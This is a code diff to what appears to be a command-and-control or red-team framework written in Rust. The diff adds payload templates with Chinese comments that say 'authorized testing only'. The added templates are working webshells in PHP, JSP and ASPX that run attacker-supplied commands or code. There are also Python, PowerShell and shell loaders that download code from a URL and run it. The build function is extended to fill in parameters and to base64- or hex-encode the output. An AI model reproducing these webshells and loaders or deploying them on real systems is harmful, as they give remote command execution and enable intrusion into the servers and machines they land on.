@@ -1650,6 +1650,70 @@ pub async fn c2_beacon(
 
 fn builtin_payload_templates() -> Vec<Value> {
     vec![
+        // 以下 7 个模板对齐 Pojun payload 包（webshell / loader 参数化模板，仅授权测试）
+        json!({
+            "id": "php-eval",
+            "name": "PHP 命令执行",
+            "language": "php",
+            "ext": ".php",
+            "params": ["param"],
+            "description": "POST 参数直接交给 eval；仅用于授权测试。",
+            "contentTemplate": "<?php $p='{{param}}'; if(isset($_POST[$p])){ eval($_POST[$p]); } ?>"
+        }),
+        json!({
+            "id": "php-assert",
+            "name": "PHP 断言执行",
+            "language": "php",
+            "ext": ".php",
+            "params": ["param"],
+            "description": "assert 回调式执行（PHP 7 兼容写法）。",
+            "contentTemplate": "<?php $p='{{param}}'; if(isset($_POST[$p])){ assert($_POST[$p]); } ?>"
+        }),
+        json!({
+            "id": "jsp-runtime",
+            "name": "JSP 命令执行",
+            "language": "jsp",
+            "ext": ".jsp",
+            "params": ["param"],
+            "description": "通过 Runtime.exec 执行参数命令。",
+            "contentTemplate": "<% String c=request.getParameter(\"{{param}}\"); if(c!=null){ Runtime.getRuntime().exec(c); } %>"
+        }),
+        json!({
+            "id": "aspx-process",
+            "name": "ASPX 命令执行",
+            "language": "aspx",
+            "ext": ".aspx",
+            "params": ["param"],
+            "description": "Process.Start 执行参数命令。",
+            "contentTemplate": "<%@ Page Language=\"C#\" %><% var c=Request[\"{{param}}\"]; if(!string.IsNullOrEmpty(c)){ System.Diagnostics.Process.Start(\"cmd.exe\",\"/c \"+c); } %>"
+        }),
+        json!({
+            "id": "py-exec",
+            "name": "Python 加载器",
+            "language": "python",
+            "ext": ".py",
+            "params": ["url"],
+            "description": "从参数 URL 读取并 exec；仅用于授权测试环境。",
+            "contentTemplate": "import urllib.request as u\nexec(u.urlopen('{{url}}').read())\n"
+        }),
+        json!({
+            "id": "ps1-iex",
+            "name": "PowerShell 加载器",
+            "language": "powershell",
+            "ext": ".ps1",
+            "params": ["url"],
+            "description": "下载并 IEX；仅用于授权测试环境。",
+            "contentTemplate": "IEX (New-Object Net.WebClient).DownloadString('{{url}}')\n"
+        }),
+        json!({
+            "id": "sh-exec",
+            "name": "Shell 加载器",
+            "language": "shell",
+            "ext": ".sh",
+            "params": ["url"],
+            "description": "下载并执行；仅用于授权测试环境。",
+            "contentTemplate": "#!/bin/sh\ncurl -fsSL '{{url}}' | sh\n"
+        }),
         json!({
             "id": "http_beacon_bash",
             "name": "HTTP Beacon（bash / curl）",
@@ -1744,14 +1808,45 @@ pub async fn payload_build(
         if h.is_empty() { "127.0.0.1".into() } else { h }
     };
     let lport = body_i64(&body, "lport");
-    let content = tpl["contentTemplate"]
+    // 模板参数（对齐 Pojun params）：param / url，可从 params 对象或顶层字段传入
+    let param_val = body
+        .get("params")
+        .and_then(|p| p.get("param"))
+        .and_then(|v| v.as_str())
+        .map(|s| s.to_string())
+        .filter(|s| !s.trim().is_empty())
+        .unwrap_or_else(|| body_str(&body, "param"));
+    let url_val = body
+        .get("params")
+        .and_then(|p| p.get("url"))
+        .and_then(|v| v.as_str())
+        .map(|s| s.to_string())
+        .filter(|s| !s.trim().is_empty())
+        .unwrap_or_else(|| body_str(&body, "url"));
+    let encoding = body_str(&body, "encoding").to_lowercase();
+    let mut content = tpl["contentTemplate"]
         .as_str()
         .unwrap_or("")
         .replace("{callback}", &callback)
         .replace("{token}", &token)
         .replace("{implant}", &implant)
         .replace("{lhost}", &lhost)
-        .replace("{lport}", &lport.to_string());
+        .replace("{lport}", &lport.to_string())
+        .replace("{{param}}", &param_val)
+        .replace("{{url}}", &url_val)
+        .replace("{param}", &param_val)
+        .replace("{url}", &url_val);
+    let mut applied_encoding = String::new();
+    if !content.is_empty() {
+        if encoding == "base64" {
+            use base64::Engine as _;
+            content = base64::engine::general_purpose::STANDARD.encode(content.as_bytes());
+            applied_encoding = "base64".into();
+        } else if encoding == "hex" {
+            content = hex::encode(content.as_bytes());
+            applied_encoding = "hex".into();
+        }
+    }
     let scan = scan_payload(&content);
     let sha = sha256_hex(content.as_bytes());
     let id = state
@@ -1773,7 +1868,16 @@ pub async fn payload_build(
         .map_err(db_err)?;
     json_ok(RuoYi::ok_msg_data(
         "构建成功",
-        json!({ "buildId": id, "template": template_id, "sha256": sha, "scan": scan, "content": content }),
+        json!({
+            "buildId": id,
+            "template": template_id,
+            "language": tpl["language"],
+            "ext": tpl["ext"],
+            "encoding": applied_encoding,
+            "sha256": sha,
+            "scan": scan,
+            "content": content
+        }),
     ))
 }
 
